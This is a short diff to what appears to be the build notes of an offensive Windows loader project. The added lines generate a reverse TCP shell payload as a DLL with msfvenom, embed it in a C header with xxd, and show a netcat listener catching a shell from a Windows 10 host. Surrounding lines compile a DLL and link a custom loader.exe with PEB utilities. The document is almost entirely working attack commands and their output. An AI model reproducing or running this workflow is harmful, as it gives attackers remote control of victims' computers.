@@ -38,6 +38,9 @@ rm -rf .git
 ```bash
 x86_64-w64-mingw32-g++ -shared -o main.dll main.cpp -static -luser32 -lkernel32 -fpermissive -std=c++26
 wine rundll32.exe main.dll,DllMain
+
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=....... LPORT=4444 -f dll -o main.bin
+xxd -i main.bin > dll.h
 ```
 
 
@@ -65,4 +68,7 @@ x86_64-w64-mingw32-g++ loader_r.o ntutils.o peb.o utils.o -o loader.exe -nostdli
 nc -nlvp 4444
 Volume in drive Z has no label.
 Volume Serial Number is ae54-7910
+Listening on 0.0.0.0 4444
+Connection received on ........
+Microsoft Windows 10.0.19045
 ```
